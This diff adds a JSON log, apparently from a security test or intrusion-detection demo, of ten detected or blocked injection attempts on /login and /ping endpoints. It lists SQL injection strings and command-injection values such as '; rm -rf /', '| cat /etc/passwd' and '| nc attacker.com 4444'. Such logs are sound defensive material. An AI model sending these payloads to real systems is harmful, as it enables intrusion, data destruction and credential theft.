@@ -1,0 +1,82 @@
+[
+  {
+    "timestamp": "2026-05-21T00:32:59.064026",
+    "attack_type": "SQL Injection",
+    "payload": "' OR '1'='1",
+    "target": "/login endpoint",
+    "status": "DETECTED",
+    "severity": "HIGH"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.064171",
+    "attack_type": "SQL Injection",
+    "payload": "'; DROP TABLE users; --",
+    "target": "/login endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.064303",
+    "attack_type": "SQL Injection",
+    "payload": "' UNION SELECT * FROM users--",
+    "target": "/login endpoint",
+    "status": "DETECTED",
+    "severity": "HIGH"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.064432",
+    "attack_type": "SQL Injection",
+    "payload": "admin' --",
+    "target": "/login endpoint",
+    "status": "DETECTED",
+    "severity": "HIGH"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.064606",
+    "attack_type": "SQL Injection",
+    "payload": "' OR 1=1; --",
+    "target": "/login endpoint",
+    "status": "DETECTED",
+    "severity": "HIGH"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.067879",
+    "attack_type": "Command Injection",
+    "payload": "; ls -la",
+    "target": "/ping endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.068014",
+    "attack_type": "Command Injection",
+    "payload": "| cat /etc/passwd",
+    "target": "/ping endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.068322",
+    "attack_type": "Command Injection",
+    "payload": "&& whoami",
+    "target": "/ping endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.068461",
+    "attack_type": "Command Injection",
+    "payload": "; rm -rf /",
+    "target": "/ping endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  },
+  {
+    "timestamp": "2026-05-21T00:32:59.068596",
+    "attack_type": "Command Injection",
+    "payload": "| nc attacker.com 4444",
+    "target": "/ping endpoint",
+    "status": "BLOCKED",
+    "severity": "CRITICAL"
+  }
+]
